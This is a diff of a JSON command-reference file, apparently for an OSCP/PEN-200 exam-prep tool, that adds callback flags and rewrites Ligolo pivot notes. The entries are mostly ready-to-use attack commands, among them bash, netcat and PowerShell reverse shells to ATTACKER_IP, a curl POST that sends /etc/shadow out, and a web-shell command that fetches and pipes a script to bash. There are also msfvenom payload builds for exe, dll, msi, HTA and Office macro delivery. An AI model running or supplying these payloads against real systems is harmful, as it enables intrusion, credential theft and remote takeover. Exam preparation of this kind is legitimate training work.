-    "explanation": "For an internal target behind Ligolo, select the agent on the target network and relay port 9001 from the pivot host to the Kali listener. Use the pivot host’s internal IP in the target-side transfer command.",
-    "workflow": true,
-    "client": "ligolo"
-   },
-   {
     "cmd": "curl -X POST http://ATTACKER_IP/ -d @/etc/shadow",
     "explanation": "Runs on the TARGET. HTTP POST with the file in the request body, for when raw TCP is blocked but HTTP is not",
     "note": "python3 -m http.server answers POST with 501, so point this at something that accepts a POST body — a netcat listener will at least show you the request."
@@ -26662,23 +26688,27 @@
   "id": "v3-ref-2",
   "phase": "Reference: Shells & Payloads",
   "title": "Reverse shell one-liners",
-  "description": "Quick reference for reverse shells in different languages. Set up listener FIRST. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
+  "description": "Quick reference for reverse shells in different languages. Set up listener FIRST. For a callback through Ligolo, set Callback IP in the workspace bar to the pivot host’s IP on the target network. The copyable callback commands will use it. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1",
-    "explanation": "Runs on a Linux target. The most reliable Linux one-liner, but it needs a real bash — /bin/sh and dash do not have /dev/tcp"
+    "explanation": "Runs on a Linux target. The most reliable Linux one-liner, but it needs a real bash — /bin/sh and dash do not have /dev/tcp",
+    "callback": true
    },
    {
     "cmd": "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ATTACKER_IP 443 >/tmp/f",
-    "explanation": "Runs on a Linux target. The fallback when the target's nc has no -e, which is most of them"
+    "explanation": "Runs on a Linux target. The fallback when the target's nc has no -e, which is most of them",
+    "callback": true
    },
    {
     "cmd": "powershell -nop -c \"$c=New-Object Net.Sockets.TCPClient('ATTACKER_IP',443);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$s.Write(([text.encoding]::ASCII.GetBytes($r)),0,$r.Length)}\"",
-    "explanation": "Runs on a Windows target. The standard PowerShell callback; base64-encode it if quoting mangles it on the way in"
+    "explanation": "Runs on a Windows target. The standard PowerShell callback; base64-encode it if quoting mangles it on the way in",
+    "callback": true
    },
    {
     "cmd": "curl \"http://$IP/shell.php?cmd=$(python3 -c 'import urllib.parse;print(urllib.parse.quote(\"bash -c \\\"bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1\\\"\"))')\"",
-    "explanation": "Runs on KALI, with sudo rlwrap nc -lvnp 443 already up. Turns a ?cmd= web shell (proof of RCE, not a shell) into a reverse shell - python does the URL encoding so you are not fighting it by hand. The bash -c wrapper matters: PHP system() runs under sh, and /dev/tcp only exists in bash"
+    "explanation": "Runs on KALI, with sudo rlwrap nc -lvnp 443 already up. Turns a ?cmd= web shell (proof of RCE, not a shell) into a reverse shell - python does the URL encoding so you are not fighting it by hand. The bash -c wrapper matters: PHP system() runs under sh, and /dev/tcp only exists in bash",
+    "callback": true
    }
   ],
   "links": [
@@ -26727,7 +26757,8 @@
   "alternatives": [
    {
     "cmd": "echo 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' > ~/evil/s.sh && cd ~/evil && python3 -m http.server 8081",
-    "explanation": "Runs on KALI. The no-encoding route from a web shell: host a one-line script, then make the target fetch and pipe it (next line)"
+    "explanation": "Runs on KALI. The no-encoding route from a web shell: host a one-line script, then make the target fetch and pipe it (next line)",
+    "callback": true
    },
    {
     "cmd": "curl \"http://$IP/shell.php?cmd=curl+ATTACKER_IP/s.sh|bash\"",
@@ -27162,23 +27193,27 @@
   "id": "v3-shell-0",
   "phase": "Reference: Shells & Payloads",
   "title": "msfvenom payload generation reference",
-  "description": "msfvenom generates payloads for all platforms — it is FULLY ALLOWED, unlimited use. Only catching shells with multi/handler (msfconsole) counts as your ONE Metasploit use. Catch msfvenom payloads with nc instead to save your Metasploit attempt. Staged (/) = smaller, needs multi/handler. Stageless (_) = self-contained, works with nc. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
+  "description": "msfvenom generates payloads for all platforms — it is FULLY ALLOWED, unlimited use. Only catching shells with multi/handler (msfconsole) counts as your ONE Metasploit use. Catch msfvenom payloads with nc instead to save your Metasploit attempt. Staged (/) = smaller, needs multi/handler. Stageless (_) = self-contained, works with nc. For a callback through Ligolo, set Callback IP in the workspace bar to the pivot host’s IP on the target network. The copyable callback commands will use it. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o rev.exe",
-    "explanation": "Generated on Kali, run on a 64-bit Windows target. Stageless, so a plain nc listener catches it"
+    "explanation": "Generated on Kali, run on a 64-bit Windows target. Stageless, so a plain nc listener catches it",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f elf -o rev.elf",
-    "explanation": "Generated on Kali, run on a Linux target. Stageless ELF — chmod +x it first"
+    "explanation": "Generated on Kali, run on a Linux target. Stageless ELF — chmod +x it first",
+    "callback": true
+   },
+   {
+    "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
+    "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "sudo rlwrap nc -lvnp 443",
     "explanation": "Runs on KALI. Catches any stageless payload, and does not count as a Metasploit use"
-   },
-   {
-    "cmd": "sudo nc -lvnp 443",
-    "explanation": "Use when: rlwrap missing - same listener without it"
    }
   ],
   "links": [
@@ -27221,62 +27256,72 @@
   "interpretation": "Two things decide the command: how you can deliver the payload, and what will catch it. Pick the format from the delivery path — exe or elf for direct execution, aspx or war or php for a file upload, dll for a hijack, msi for AlwaysInstallElevated, python or c for exploit development — and pick stageless (the underscore form, shell_reverse_tcp) so that nc catches it and you keep your single Metasploit use for something that needs it. Staged payloads (the slash form) require multi/handler and will connect and then hang against a plain listener, which looks exactly like a broken payload. The error that costs the most time is LHOST: it must be your VPN address, not your LAN address, and msfvenom will happily build a payload that calls back to an unreachable IP. Architecture matters next — a 64-bit payload will not run in a 32-bit process, so when in doubt build both. Finally, a stock msfvenom EXE on disk is among the most reliably detected files you can write to a Windows host, so if execution dies instantly with no callback, assume the file was removed rather than that the command was wrong, and change technique rather than re-encoding the same payload.",
   "alternatives": [
    {
-    "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
-    "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true,
-    "client": "ligolo"
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Use when: rlwrap missing - same listener without it"
    },
    {
     "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o rev32.exe",
-    "explanation": "32-bit Windows stageless — use it when the target is x86 or you cannot tell"
+    "explanation": "32-bit Windows stageless — use it when the target is x86 or you cannot tell",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p php/reverse_php LHOST=ATTACKER_IP LPORT=443 -o shell.php",
-    "explanation": "PHP reverse shell for a web upload. Strip the leading <?php if you are pasting into an existing PHP file"
+    "explanation": "PHP reverse shell for a web upload. Strip the leading <?php if you are pasting into an existing PHP file",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f war -o shell.war",
     "explanation": "WAR for a Tomcat manager upload, deployed through /manager/text/deploy",
-    "note": "Needs Tomcat manager credentials and the deploy endpoint reachable."
+    "note": "Needs Tomcat manager credentials and the deploy endpoint reachable.",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f aspx -o shell.aspx",
-    "explanation": "ASPX payload for an IIS upload"
+    "explanation": "ASPX payload for an IIS upload",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f dll -o evil.dll",
-    "explanation": "DLL, for DLL hijacking, service binary replacement or rundll32"
+    "explanation": "DLL, for DLL hijacking, service binary replacement or rundll32",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f msi -o evil.msi",
-    "explanation": "MSI, for AlwaysInstallElevated: msiexec /quiet /qn /i evil.msi"
+    "explanation": "MSI, for AlwaysInstallElevated: msiexec /quiet /qn /i evil.msi",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f python -v shellcode",
-    "explanation": "Windows shellcode as a Python variable, for exploit scripts and buffer overflows"
+    "explanation": "Windows shellcode as a Python variable, for exploit scripts and buffer overflows",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f c -b '\\x00\\x0a\\x0d'",
-    "explanation": "C shellcode with bad characters excluded — null, newline and carriage return"
+    "explanation": "C shellcode with bad characters excluded — null, newline and carriage return",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f python -v buf",
-    "explanation": "Linux 64-bit shellcode as a Python variable, for BOF work"
+    "explanation": "Linux 64-bit shellcode as a Python variable, for BOF work",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f hta-psh -o evil.hta",
     "explanation": "HTA payload that launches PowerShell, for client-side delivery",
-    "note": "Client-side delivery, so it needs a user to open it. Worth knowing where it fits, rarely the path on a standard machine."
+    "note": "Client-side delivery, so it needs a user to open it. Worth knowing where it fits, rarely the path on a standard machine.",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f vba-psh",
     "explanation": "VBA macro body to paste into an Office document's macro editor",
-    "note": "Same: needs a user to enable macros."
+    "note": "Same: needs a user to enable macros.",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -e x64/xor_dynamic -i 3 -o encoded.exe",
     "explanation": "Encoded EXE. The encoder changes the bytes; it does not change what the payload does",
-    "note": "Encoders were designed to avoid bad characters, not to defeat antivirus. Public encoder output is itself well known to current defences, so do not plan around it."
+    "note": "Encoders were designed to avoid bad characters, not to defeat antivirus. Public encoder output is itself well known to current defences, so do not plan around it.",
+    "callback": true
    },
    {
     "cmd": "sudo rlwrap nc -lvnp 443",
@@ -27375,7 +27420,7 @@
   "id": "v3-shell-2",
   "phase": "Reference: Shells & Payloads",
   "title": "Windows reverse shells without PowerShell",
-  "description": "When PowerShell is blocked or monitored, use native Windows binaries to get a shell. LOLBAS techniques + pre-compiled binaries. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
+  "description": "When PowerShell is blocked or monitored, use native Windows binaries to get a shell. LOLBAS techniques + pre-compiled binaries. For a callback through Ligolo, set Callback IP in the workspace bar to the pivot host’s IP on the target network. The copyable callback commands will use it. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "",
@@ -27500,7 +27545,8 @@
    {
     "cmd": "cmd /c \"%TEMP%\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
     "explanation": "Run it with sudo rlwrap nc -lvnp 443 waiting on Kali",
-    "section": "RUN"
+    "section": "RUN",
+    "callback": true
    },
    {
     "cmd": "cmd /c \"start /b %TEMP%\\rev.exe\"",
@@ -31903,7 +31949,7 @@
   "id": "v3-ref-6",
   "phase": "Reference: Metasploit (1 Machine Only)",
   "title": "⚠️ Metasploit Framework — RESTRICTED",
-  "description": "You may use Metasploit/Meterpreter on exactly ONE target machine. Choose wisely — save it for a machine you can't crack manually. Once used, every MSF action counts against that machine. multi/handler with msfvenom payload = Metasploit use. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
+  "description": "You may use Metasploit/Meterpreter on exactly ONE target machine. Choose wisely — save it for a machine you can't crack manually. Once used, every MSF action counts against that machine. multi/handler with msfvenom payload = Metasploit use. For a callback through Ligolo, set Callback IP in the workspace bar to the pivot host’s IP on the target network. The copyable callback commands will use it. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "msfconsole -q",
@@ -31915,7 +31961,8 @@
    },
    {
     "cmd": "set LHOST ATTACKER_IP\nset LPORT 443\nexploit -j",
-    "explanation": "Set the listener and run it as a background job so the console stays usable. One command per line - msfconsole has no chaining"
+    "explanation": "Set the listener and run it as a background job so the console stays usable. One command per line - msfconsole has no chaining",
+    "callback": true
    }
   ],
   "links": [
@@ -31961,7 +32008,8 @@
    },
    {
     "cmd": "msfconsole -q -x \"use multi/handler; set payload windows/x64/shell_reverse_tcp; set LHOST ATTACKER_IP; set LPORT 443; set ExitOnSession false; run -j\"",
-    "explanation": "ExitOnSession false plus run -j keeps the handler alive for a second shell. multi/handler is allowed on every target"
+    "explanation": "ExitOnSession false plus run -j keeps the handler alive for a second shell. multi/handler is allowed on every target",
+    "callback": true
    },
    {
     "cmd": "search '<service_name>'",
@@ -33238,25 +33286,29 @@
   "kind": "reference",
   "env": "kali",
   "title": "msfvenom",
-  "description": "Payload generation only - this does not count as Metasploit use on the exam. Reverse shells as exe, elf, war, dll and raw shellcode for a public exploit. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
+  "description": "Payload generation only - this does not count as Metasploit use on the exam. Reverse shells as exe, elf, war, dll and raw shellcode for a public exploit. For a callback through Ligolo, set Callback IP in the workspace bar to the pivot host’s IP on the target network. The copyable callback commands will use it. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
   "manual": "MsfVenom - a Metasploit standalone payload generator.\nAlso a replacement for msfpayload and msfencode.\nUsage: /usr/bin/msfvenom [options] <var=val>\nExample: /usr/bin/msfvenom -p windows/meterpreter/reverse_tcp LHOST=<IP> -f exe -o payload.exe\n\nOptions:\n    -l, --list            <type>     List all modules for [type]. Types are: payloads, encoders, nops, platforms, archs, encrypt, formats, all\n    -p, --payload         <payload>  Payload to use (--list payloads to list, --list-options for arguments). Specify '-' or STDIN for custom\n        --list-options               List --payload <value>'s standard, advanced and evasion options\n    -f, --format          <format>   Output format (use --list formats to list)\n    -e, --encoder         <encoder>  The encoder to use (use --list encoders to list)\n        --service-name    <value>    The service name to use when generating a service binary\n        --sec-name        <value>    The new section name to use when generating large Windows binaries. Default: random 4-character alpha string\n        --smallest                   Generate the smallest possible payload using all available encoders\n        --encrypt         <value>    The type of encryption or encoding to apply to the shellcode (use --list encrypt to list)\n        --encrypt-key     <value>    A key to be used for --encrypt\n        --encrypt-iv      <value>    An initialization vector for --encrypt\n    -a, --arch            <arch>     The architecture to use for --payload and --encoders (use --list archs to list)\n        --platform        <platform> The platform for --payload (use --list platforms to list)\n    -o, --out             <path>     Save the payload to a file\n    -b, --bad-chars       <list>     Characters to avoid example: '\\x00\\xff'\n    -n, --nopsled         <length>   Prepend a nopsled of [length] size on to the payload\n        --pad-nops                   Use nopsled size specified by -n <length> as the total payload size, auto-prepending a nopsled of quantity (nops minus payload length)\n    -s, --space           <length>   The maximum size of the resulting payload\n        --encoder-space   <length>   The maximum size of the encoded payload (defaults to the -s value)\n    -i, --iterations      <count>    The number of times to encode the payload\n    -c, --add-code        <path>     Specify an additional win32 shellcode file to include\n    -x, --template        <path>     Specify a custom executable file to use as a template\n    -k, --keep                       Preserve the --template behaviour and inject the payload as a new thread\n    -v, --var-name        <value>    Specify a custom variable name to use for certain output formats\n    -t, --timeout         <second>   The number of seconds to wait when reading the payload from STDIN (default 30, 0 to disable)\n        --refresh-cache              Rebuild the module metadata cache from disk before listing\n    -h, --help                       Show this message",
   "commands": [
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o rev.exe",
-    "explanation": "Windows reverse shell exe"
+    "explanation": "Windows reverse shell exe",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f elf -o rev.elf",
-    "explanation": "Linux reverse shell"
+    "explanation": "Linux reverse shell",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f war -o rev.war",
-    "explanation": "Tomcat WAR"
+    "explanation": "Tomcat WAR",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 EXITFUNC=thread -f c -b '\\x00\\x0a\\x0d'",
-    "explanation": "Shellcode for a public exploit, bad chars excluded"
+    "explanation": "Shellcode for a public exploit, bad chars excluded",
+    "callback": true
    }
   ],
   "alternatives": [
@@ -33268,15 +33320,18 @@
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f dll -o rev.dll",
-    "explanation": "A DLL for hijacking"
+    "explanation": "A DLL for hijacking",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f msi -o rev.msi",
-    "explanation": "An MSI for AlwaysInstallElevated"
+    "explanation": "An MSI for AlwaysInstallElevated",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f aspx -o rev.aspx",
-    "explanation": "IIS upload"
+    "explanation": "IIS upload",
+    "callback": true
    },
    {
     "cmd": "msfvenom -l payloads | grep -i reverse",
@@ -33857,11 +33912,12 @@
   "id": "v3-ref-phish-office",
   "phase": "Reference: Client-Side Attacks",
   "title": "Office macro payloads (VBA)",
-  "description": "VBA macros in Word/Excel are a core PEN-200 client-side vector. The simulated user opens the document and clicks 'Enable Content'. Your macro downloads and executes a payload. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
+  "description": "VBA macros in Word/Excel are a core PEN-200 client-side vector. The simulated user opens the document and clicks 'Enable Content'. Your macro downloads and executes a payload. For a callback through Ligolo, set Callback IP in the workspace bar to the pivot host’s IP on the target network. The copyable callback commands will use it. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o payload.exe",
-    "explanation": "Build the stageless reverse-shell executable the macro will fetch and run"
+    "explanation": "Build the stageless reverse-shell executable the macro will fetch and run",
+    "callback": true
    },
    {
     "cmd": "python3 -m http.server 80",
@@ -33869,13 +33925,15 @@
     "note": "Binding port 80 needs root."
    },
    {
+    "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
+    "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
+    "workflow": true,
+    "client": "ligolo"
+   },
+   {
     "cmd": "sudo rlwrap nc -lvnp 443",
     "explanation": "Catch the shell. Start the listener before anything is delivered",
     "note": "Binding port 443 needs root."
-   },
-   {
-    "cmd": "sudo nc -lvnp 443",
-    "explanation": "Use when: rlwrap missing - same listener without it"
    }
   ],
   "links": [
@@ -33924,10 +33982,8 @@
   ],
   "alternatives": [
    {
-    "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
-    "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true,
-    "client": "ligolo"
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Use when: rlwrap missing - same listener without it"
    }
   ]
  },
@@ -33935,7 +33991,7 @@
   "id": "v3-ref-phish-hta",
   "phase": "Reference: Client-Side Attacks",
   "title": "HTA payloads (mshta.exe)",
-  "description": "HTML Applications (.hta) execute via mshta.exe — built into Windows. The user clicks a link or opens the file, and your embedded VBScript/JScript runs with full privileges. No Office needed. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
+  "description": "HTML Applications (.hta) execute via mshta.exe — built into Windows. The user clicks a link or opens the file, and your embedded VBScript/JScript runs with full privileges. No Office needed. For a callback through Ligolo, set Callback IP in the workspace bar to the pivot host’s IP on the target network. The copyable callback commands will use it. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
@@ -33945,7 +34001,8 @@
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f hta-psh -o evil.hta",
-    "explanation": "Generate the HTA with a PowerShell-based reverse shell inside it"
+    "explanation": "Generate the HTA with a PowerShell-based reverse shell inside it",
+    "callback": true
    },
    {
     "cmd": "python3 -m http.server 80",
